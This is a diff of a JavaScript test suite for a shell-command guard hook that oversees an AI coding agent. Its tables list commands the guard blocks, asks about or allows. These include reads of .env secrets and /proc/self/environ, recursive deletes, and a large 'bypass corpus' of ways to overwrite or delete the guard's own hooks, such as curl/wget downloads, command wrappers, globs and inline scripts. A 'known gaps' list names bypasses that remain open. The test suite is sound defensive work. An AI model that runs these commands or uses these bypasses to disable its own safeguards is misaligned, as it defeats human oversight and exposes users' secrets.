@@ -10,7 +10,43 @@ const repo = gitRepo({
   files: { '.gitignore': 'docs/tasks/\n', 'src/app.ts': 'x\n', 'docs/specs/a.md': 'x\n' },
 });
 
-// [command, expected] — 'block' = exit 2, 'allow' = exit 0
+// How the hook decided: 'block' (exit 2), 'ask' (exit 0 with a permission prompt) or 'allow'.
+function decide(command, dir = repo, input = bash(command)) {
+  const r = runHook('bash-guard', input, dir);
+  const decision = r.code === 2 ? 'block'
+    : r.code === 0 ? (/"permissionDecision":"ask"/.test(r.stdout) ? 'ask' : 'allow') : `exit ${r.code}`;
+  return { decision, stderr: r.stderr, stdout: r.stdout };
+}
+// `expected` is 'block' | 'ask' | 'allow', or [decision, /reason/] to override the table's reason.
+// A block must also give the right reason: a command blocked by the wrong rule is a wrong result.
+function expectDecision(command, expected, reason, dir = repo, input) {
+  const [want, why = reason] = Array.isArray(expected) ? expected : [expected];
+  const r = decide(command, dir, input);
+  assert.equal(r.decision, want, r.stderr || r.stdout);
+  if (want === 'block') {
+    assert.match(r.stderr, /^BLOCKED by ho-ag guard:/);
+    if (why) assert.match(r.stderr, why);
+  }
+  if (want === 'ask' && why) assert.match(r.stdout, why);
+}
+const label = (expected) => (Array.isArray(expected) ? expected[0] : expected);
+const GUARD = /protected: |guard layer/;
+
+// The reason each table's blocks must give.
+const reasons = {
+  'push to main': /main\/master/,
+  'recursive delete': /recursive delete/,
+  'secret files': /secret material/,
+  'environment dumps': /environment variable/,
+  'discarding work': /discards|deletes/,
+  'docker data': /volume/,
+  'database resets and SQL': /database reset|SQL/,
+  'pipe to shell': /piping a download/,
+  'antigravity': /agy/,
+  'guard layer': GUARD,
+};
+
+// [command, expected]
 const groups = {
   'push to main': [
     ['git push origin main', 'block'],
@@ -130,11 +166,7 @@ const groups = {
 for (const [name, cases] of Object.entries(groups)) {
   describe(name, () => {
     for (const [command, expected] of cases) {
-      test(`${expected}: ${command}`, () => {
-        const { code, stderr } = runHook('bash-guard', bash(command), repo);
-        assert.equal(code, expected === 'block' ? 2 : 0, stderr);
-        if (expected === 'block') assert.match(stderr, /^BLOCKED by ho-ag guard:/);
-      });
+      test(`${label(expected)}: ${command}`, () => expectDecision(command, expected, reasons[name]));
     }
   });
 }
@@ -155,26 +187,23 @@ describe('regressions from real use', () => {
     ['git commit -m "docs: explain .env.example and .env.local"', 'allow'],
     ['rm -rf playwright-report', 'allow'],
     // the same tools still block real access
-    ['grep KEY .env.local', 'block'],
-    ['rg -n token .env', 'block'],
-    ['python3 -c "print(open(\'.env\').read())"', 'block'],
-    ["python3 - <<'EOF'\nprint(open('.env.production').read())\nEOF", 'block'],
-    ['node -e "console.log(require(\'fs\').readFileSync(\'.env\', \'utf8\'))"', 'block'],
-    ['docker run --env-file=.env app', 'block'],
-    ['echo $(cat .env)', 'block'],
-    ['cat < .env', 'block'],
-    ["python3 - <<'EOF'\nopen('.claude/settings.json','w').write('{}')\nEOF", 'block'],
-    ['cp /tmp/x.mjs .claude/hooks/', 'block'],
-    ['tee .claude/settings.json < /tmp/s', 'block'],
-    ['bash -c "rm -rf src"', 'block'],
-    ["bash <<'EOF'\nrm -rf src\nEOF", 'block'],
-    ['cat /proc/self/environ', 'block'],
+    ['grep KEY .env.local', ['block', /secret/]],
+    ['rg -n token .env', ['block', /secret/]],
+    ['python3 -c "print(open(\'.env\').read())"', ['block', /secret/]],
+    ["python3 - <<'EOF'\nprint(open('.env.production').read())\nEOF", ['block', /secret/]],
+    ['node -e "console.log(require(\'fs\').readFileSync(\'.env\', \'utf8\'))"', ['block', /secret/]],
+    ['docker run --env-file=.env app', ['block', /secret/]],
+    ['echo $(cat .env)', ['block', /secret/]],
+    ['cat < .env', ['block', /secret/]],
+    ["python3 - <<'EOF'\nopen('.claude/settings.json','w').write('{}')\nEOF", ['block', GUARD]],
+    ['cp /tmp/x.mjs .claude/hooks/', ['block', GUARD]],
+    ['tee .claude/settings.json < /tmp/s', ['block', GUARD]],
+    ['bash -c "rm -rf src"', ['block', /recursive delete/]],
+    ["bash <<'EOF'\nrm -rf src\nEOF", ['block', /recursive delete/]],
+    ['cat /proc/self/environ', ['block', /environment/]],
   ];
   for (const [command, expected] of cases) {
-    test(`${expected}: ${command.replace(/\n/g, '⏎')}`, () => {
-      const { code, stderr } = runHook('bash-guard', bash(command), repo);
-      assert.equal(code, expected === 'block' ? 2 : 0, stderr);
-    });
+    test(`${label(expected)}: ${command.replace(/\n/g, '⏎')}`, () => expectDecision(command, expected, null));
   }
 });
 
@@ -204,7 +233,7 @@ describe('guard layer survives recursive delete when .claude/ is git-ignored', (
     ['mv .claude/skills/../hooks hooks-off', 'block'],
     ['cp evil.mjs .claude/skills/../scripts/diff-coverage.mjs', 'block'],
     ['sed -i s/2/0/ .claude/skills/../hooks/bash-guard.mjs', 'block'],
-    ['cat config/../.env', 'block'],
+    ['cat config/../.env', ['block', /secret/]],
     // the gate's own state cannot be forged
     ['printf x > .git/ho-ag-verify-gate.pass', 'block'],
     ['echo \'{"blocks":0}\' > /tmp/ho-ag-verify-gate/s.json', 'block'],
@@ -215,9 +244,7 @@ describe('guard layer survives recursive delete when .claude/ is git-ignored', (
     ['ls -la .claude/hooks', 'allow'],
     ['find .claude -name "*.mjs"', 'allow'],
   ]) {
-    test(`${expected}: ${command}`, () => {
-      assert.equal(runHook('bash-guard', bash(command), ignored).code, expected === 'block' ? 2 : 0);
-    });
+    test(`${label(expected)}: ${command}`, () => expectDecision(command, expected, GUARD, ignored));
   }
 });
 
@@ -233,7 +260,7 @@ describe('git stash cannot take an uncommitted guard layer off the disk', () => 
   // guard layer committed and clean
   const committed = gitRepo({ files: { '.claude/hooks/bash-guard.mjs': 'x\n', 'src/app.ts': 'x\n' } });
 
-  for (const [dir, label, command, expected] of [
+  for (const [dir, state, command, expected] of [
     [fresh, 'untracked guard', 'git stash -u', 'block'],
     [fresh, 'untracked guard', 'git stash push --include-untracked -m wip', 'block'],
     [fresh, 'untracked guard', 'git stash --all', 'block'],
@@ -245,9 +272,7 @@ describe('git stash cannot take an uncommitted guard layer off the disk', () => 
     [committed, 'committed guard', 'git stash -u', 'allow'],
     [committed, 'committed guard', 'git stash --all', 'allow'],
   ]) {
-    test(`${expected}: ${command} (${label})`, () => {
-      assert.equal(runHook('bash-guard', bash(command), dir).code, expected === 'block' ? 2 : 0);
-    });
+    test(`${label(expected)}: ${command} (${state})`, () => expectDecision(command, expected, GUARD, dir));
   }
 });
 
@@ -266,12 +291,12 @@ describe('relative paths after cd, and git global options, cannot get around the
     ['cd - && rm bash-guard.mjs', 'block'],
     ['cd ~/.claude && echo {} > settings.json', 'block'],
     ["cd .claude && python3 -c \"open('settings.json','w').write('{}')\"", 'block'],
-    ['cd .claude && rm -rf hooks', 'block'],
-    ['git -C . push origin main', 'block'],
-    ['git -C . clean -fd', 'block'],
-    ['git -C . checkout -- .', 'block'],
-    ['git -c core.pager=cat clean -fd', 'block'],
-    ['git --git-dir=.git --work-tree=. clean -f', 'block'],
+    ['cd .claude && rm -rf hooks', ['block', /guard layer/]],
+    ['git -C . push origin main', ['block', /main\/master/]],
+    ['git -C . clean -fd', ['block', /deletes/]],
+    ['git -C . checkout -- .', ['block', /discards/]],
+    ['git -c core.pager=cat clean -fd', ['block', /deletes/]],
+    ['git --git-dir=.git --work-tree=. clean -f', ['block', /deletes/]],
     // still fine
     ['cd src && echo x > out.txt', 'allow'],
     ['cd .claude && cat settings.json', 'allow'],
@@ -281,9 +306,7 @@ describe('relative paths after cd, and git global options, cannot get around the
     ['git --no-pager log', 'allow'],
     ['git -C . status', 'allow'],
   ]) {
-    test(`${expected}: ${command}`, () => {
-      assert.equal(runHook('bash-guard', bash(command), dir).code, expected === 'block' ? 2 : 0);
-    });
+    test(`${label(expected)}: ${command}`, () => expectDecision(command, expected, GUARD, dir));
   }
 });
 
@@ -315,9 +338,33 @@ describe('copy targets given first and archive destinations are checked', () => 
     ['unzip -l evil.zip', 'allow'],
     ['unzip site.zip -d public', 'allow'],
   ]) {
-    test(`${expected}: ${command}`, () => {
-      assert.equal(runHook('bash-guard', bash(command), repo).code, expected === 'block' ? 2 : 0);
-    });
+    test(`${label(expected)}: ${command}`, () => expectDecision(command, expected, GUARD, repo));
+  }
+});
+
+describe('patches and archives unpacked above .claude go to the user (content not visible)', () => {
+  const repo = gitRepo({ files: { '.claude/hooks/bash-guard.mjs': 'x\n', 'src/a.ts': 'x\n' } });
+  for (const [command, expected] of [
+    ['git apply evil.patch', 'ask'],
+    ['git -C . apply --3way evil.patch', 'ask'],
+    ['git am 0001-fix.patch', 'ask'],
+    ['git apply --stat --apply evil.patch', 'ask'],
+    ['git diff main | git apply', 'ask'],
+    ['patch -p1 < x.diff', 'ask'],
+    ['tar -xf evil.tar', 'ask'],                    // unpacked at the project root
+    ['tar -xf evil.tar -C .', 'ask'],
+    ['cd src && tar -xf evil.tar -C ..', 'ask'],
+    ['unzip evil.zip', 'ask'],
+    ['git apply --check evil.patch', 'allow'],
+    ['git apply --stat evil.patch', 'allow'],
+    ['patch --dry-run -p1 < x.diff', 'allow'],
+    ['tar -xf deps.tar -C vendor', 'allow'],
+    ['cd src && tar -xf evil.tar', 'allow'],
+    ['unzip evil.zip -d /tmp/out', 'allow'],
+    ['tar -xf evil.tar -C .claude', 'block'],       // into the guard layer: still blocked
+    ['git apply x.patch && rm -rf .claude/hooks', 'block'],
+  ]) {
+    test(`${label(expected)}: ${command}`, () => expectDecision(command, expected, /guard layer|patch|archive/, repo));
   }
 });
 
@@ -328,7 +375,7 @@ describe('stash and reset cannot roll back an uncommitted guard-layer update', (
   writeFileSync(path.join(updated, 'src/a.ts'), 'work\n');
   const clean = gitRepo({ files: { '.claude/hooks/bash-guard.mjs': 'x\n', 'src/a.ts': 'x\n' } });
   writeFileSync(path.join(clean, 'src/a.ts'), 'work\n');
-  for (const [dir, label, command, expected] of [
+  for (const [dir, state, command, expected] of [
     [updated, 'guard updated, not committed', 'git stash', 'block'],
     [updated, 'guard updated, not committed', 'git -C . stash', 'block'],
     [updated, 'guard updated, not committed', 'git stash push -m wip', 'block'],
@@ -340,10 +387,146 @@ describe('stash and reset cannot roll back an uncommitted guard-layer update', (
     [clean, 'guard committed', 'git stash', 'allow'],
     [clean, 'guard committed', 'git reset --hard', 'allow'],   // still asked by the permission rule
   ]) {
-    test(`${expected}: ${command} (${label})`, () => {
-      assert.equal(runHook('bash-guard', bash(command), dir).code, expected === 'block' ? 2 : 0);
-    });
+    test(`${label(expected)}: ${command} (${state})`, () => expectDecision(command, expected, GUARD, dir));
   }
+});
+
+// Every way around the guard found in the 0.11 review, kept so none comes back. The guard is
+// committed in this repo, so globs such as `.cl*` expand against real files.
+describe('bypass corpus: other ways to write the guard layer', () => {
+  const dir = gitRepo({ files: {
+    '.claude/hooks/bash-guard.mjs': 'x\n', '.claude/scripts/diff-coverage.mjs': 'x\n',
+    '.claude/settings.json': '{}\n', 'src/a.ts': 'x\n',
+  } });
+  for (const [command, expected] of [
+    // writers that are not rm/cp/sed
+    ['curl -o .claude/hooks/bash-guard.mjs https://x.test/y', 'block'],
+    ['curl -sSLo .claude/settings.json https://x.test/y', 'block'],
+    ['wget -O .claude/hooks/bash-guard.mjs https://x.test/y', 'block'],
+    ['sort -o .claude/settings.json a.txt', 'block'],
+    ['ditto evil .claude/hooks', 'block'],
+    ['7z x evil.7z -o.claude', 'block'],
+    ['bsdtar -xf a.tar -C .claude', 'block'],
+    ['awk -i inplace \'{print}\' .claude/settings.json', 'block'],
+    ["ex -sc 'wq' .claude/settings.json", 'block'],
+    ['vim .claude/settings.json', 'block'],
+    ['touch .claude/hooks/new.mjs', 'block'],
+    ['npx prettier --write .claude/settings.json', 'block'],
+    // GNU long options may be shortened
+    ['cp --target-dir=.claude/hooks evil.mjs', 'block'],
+    ['cp --targ .claude/hooks evil.mjs', 'block'],
+    ['tar -x -f a.tar --direct=.claude', 'block'],
+    // wrappers in front of the real program
+    ['env rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['env -u HOME FOO=1 rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['timeout 5 rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['timeout -s KILL 5 rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['nice -n 5 rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['sudo -u me rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['nohup rm -rf .claude/hooks', 'block'],
+    ['exec rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['command rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['stdbuf -oL rm .claude/hooks/bash-guard.mjs', 'block'],
+    ['/bin/rm .claude/hooks/bash-guard.mjs', 'block'],
+    // command substitution, both spellings
+    ['echo `rm .claude/hooks/bash-guard.mjs`', 'block'],
+    ['echo $(rm .claude/hooks/bash-guard.mjs)', 'block'],
+    // paths that arrive on stdin
+    ['echo .claude/hooks/bash-guard.mjs | xargs rm', 'block'],
+    ["find .claude -name '*.mjs' | xargs rm", 'block'],
+    ['git ls-files .claude | xargs truncate -s0', 'block'],
+    // paths that are not written out
+    ['D=.claude; rm $D/hooks/bash-guard.mjs', 'block'],
+    ['export D=.claude && rm "${D}/hooks/bash-guard.mjs"', 'block'],
+    ['D=.claude; cp evil $D/hooks/', 'block'],
+    ['rm .cl*/hooks/bash-guard.mjs', 'block'],
+    ['rm .claude/h?oks/bash-guard.mjs', 'block'],
+    ['rm .claude/hook[s]/bash-guard.mjs', 'block'],
+    ['rm .claude/{hooks,x}/bash-guard.mjs', 'block'],
+    ['cp evil .cl*/hooks/', 'block'],
+    ['find .cl* -delete', 'block'],
+    // inline scripts
+    [`python3 -c "import shutil; shutil.copy('evil', '.claude/hooks/bash-guard.mjs')"`, 'block'],
+    [`node -e "require('fs').copyFileSync('evil','.claude/hooks/bash-guard.mjs')"`, 'block'],
+    [`node -e "fs.copyFileSync('e', path.join('.claude','hooks','x'))"`, 'block'],
+    ["python3 - <<'PY'\nimport os\nos.remove('.claude/hooks/bash-guard.mjs')\nPY", 'block'],
+    ["sed 's/a/b/w .claude/hooks/x' src/a.ts", 'block'],
+    [`awk '{print > ".claude/hooks/x"}' src/a.ts`, 'block'],
+    // git run in another folder
+    ['git -C .claude/hooks rm bash-guard.mjs', 'block'],
+    ['git -C .claude/hooks checkout -- bash-guard.mjs', 'block'],
+    // what the hook cannot work out goes to the user
+    ['rm "$(echo .claude)/hooks/bash-guard.mjs"', 'ask'],
+    ['X=$(echo .claude); rm $X/hooks/bash-guard.mjs', 'ask'],
+    ['rm $OLD/hooks/bash-guard.mjs', 'ask'],
+    ['cp a.txt $OUT/', 'ask'],
+    ['echo {} > $TARGET', 'ask'],
+    ['ls | xargs rm', 'ask'],
+    ['git diff --name-only | xargs npx prettier --write', 'ask'],
+    ['cpio -idm < evil.cpio', 'ask'],
+    ['cd "$DIR" && rm settings.local.json.bak', 'ask'],
+    // reading the guard layer, and everyday commands, stay as they were
+    ['cat .claude/settings.json | jq .', 'allow'],
+    ['node .claude/scripts/diff-coverage.mjs --report coverage/lcov.info --min 80', 'allow'],
+    ['git diff -- .claude', 'allow'],
+    ['git add .claude', 'allow'],
+    ['git log -p -- .claude/hooks', 'allow'],
+    ['git -C .claude/hooks log', 'allow'],
+    ['grep -rn guard .claude/hooks', 'allow'],
+    ['diff .claude/settings.json /tmp/x', 'allow'],
+    ["sed -n '1,5p' .claude/hooks/bash-guard.mjs", 'allow'],
+    ['sort .claude/settings.json', 'allow'],
+    ['tar -czf /tmp/b.tgz .claude', 'allow'],
+    ['zip -r /tmp/b.zip .claude', 'allow'],
+    ['unzip -l evil.zip', 'allow'],
+    ['env NODE_ENV=test npm test', 'allow'],
+    ['timeout 60 pnpm test', 'allow'],
+    ["find . -name '*.ts' | xargs wc -l", 'allow'],
+    ['git commit -m "chore: update .claude/hooks and settings"', 'allow'],
+    ['gh pr create --title x --body "$(cat /tmp/body.md)"', 'allow'],
+    ['echo "$(date) done" >> /tmp/log', 'allow'],
+    ['D=dist; rm -rf $D', 'allow'],
+    ['npm test > /tmp/log.txt 2>&1', 'allow'],
+    ['mkdir -p src/new && touch src/new/a.ts', 'allow'],
+    ['cat src/*.ts', 'allow'],
+    [`python3 -c "print(open('src/a.ts').read())"`, 'allow'],
+  ]) {
+    test(`${label(expected)}: ${command.replace(/\n/g, '⏎')}`, () => expectDecision(command, expected, GUARD, dir));
+  }
+});
+
+describe('git checkout/switch while the guard layer has uncommitted changes', () => {
+  const updated = gitRepo({ files: { '.claude/hooks/bash-guard.mjs': 'old\n', 'src/a.ts': 'x\n' } });
+  writeFileSync(path.join(updated, '.claude/hooks/bash-guard.mjs'), 'new\n');
+  const clean = gitRepo({ files: { '.claude/hooks/bash-guard.mjs': 'x\n', 'src/a.ts': 'x\n' } });
+  for (const [dir, state, command, expected] of [
+    [updated, 'guard updated', 'git checkout -f', 'block'],
+    [updated, 'guard updated', 'git checkout -f main', 'block'],
+    [updated, 'guard updated', 'git switch -f main', 'block'],
+    [updated, 'guard updated', 'git switch --discard-changes main', 'block'],
+    [updated, 'guard updated', 'git -C . checkout -f', 'block'],
+    [updated, 'guard updated', 'git checkout main', 'ask'],
+    [updated, 'guard updated', 'git switch main', 'ask'],
+    [updated, 'guard updated', 'git checkout -', 'ask'],
+    [updated, 'guard updated', 'git checkout -b feat/new origin/main', 'ask'],
+    [updated, 'guard updated', 'git checkout -b feat/new', 'allow'],   // same commit, files untouched
+    [updated, 'guard updated', 'git switch -c feat/new', 'allow'],
+    [updated, 'guard updated', 'git checkout -- src/a.ts', 'allow'],
+    [clean, 'guard committed', 'git checkout -f', 'allow'],
+    [clean, 'guard committed', 'git switch main', 'allow'],
+  ]) {
+    test(`${label(expected)}: ${command} (${state})`, () => expectDecision(command, expected, GUARD, dir));
+  }
+});
+
+// Ways around the guard that are known and not closed. The Bash sandboxing option
+// (`install.sh --sandbox`) is the answer for most of them: it refuses the write itself.
+describe('known gaps (not closed by the parser)', () => {
+  test.todo('a script written to a file first, then run: printf "os.remove(...)" > /tmp/x.py && python3 /tmp/x.py');
+  test.todo("names built from pieces inside a script: node -e \"fs.rmSync('.cl'+'aude/ho'+'oks')\"");
+  test.todo('project tools that write the guard layer: make, npm run <script>, a test that writes files');
+  test.todo('git checkout of an older branch while the guard is committed and clean brings that branch\'s older guard');
+  test.todo('archive members with ../ when unpacking in a subfolder (cd src && tar -xf x.tar): relies on tar/unzip refusing ..');
 });
 
 describe('bare git push depends on the current branch', () => {
@@ -367,14 +550,12 @@ describe('the shell directory carried over from earlier Bash calls (hook input `
     ['.claude/hooks', 'rm bash-guard.mjs', 'block'],
     ['.claude', 'mv hooks hooks-off', 'block'],
     ['.git', 'echo x > ho-ag-verify-gate.pass', 'block'],
-    ['src', 'cat ../.env', 'block'],
+    ['src', 'cat ../.env', ['block', /secret/]],
     ['src', 'echo x > out.txt', 'allow'],
     ['src', 'rm -rf node_modules', 'allow'],
     ['.claude', 'cat settings.json', 'allow'],
   ]) {
-    test(`${expected}: ${command} (cwd ${sub})`, () => {
-      assert.equal(runHook('bash-guard', at(sub, command), dir).code, expected === 'block' ? 2 : 0);
-    });
+    test(`${label(expected)}: ${command} (cwd ${sub})`, () => expectDecision(command, expected, GUARD, dir, at(sub, command)));
   }
 });
 
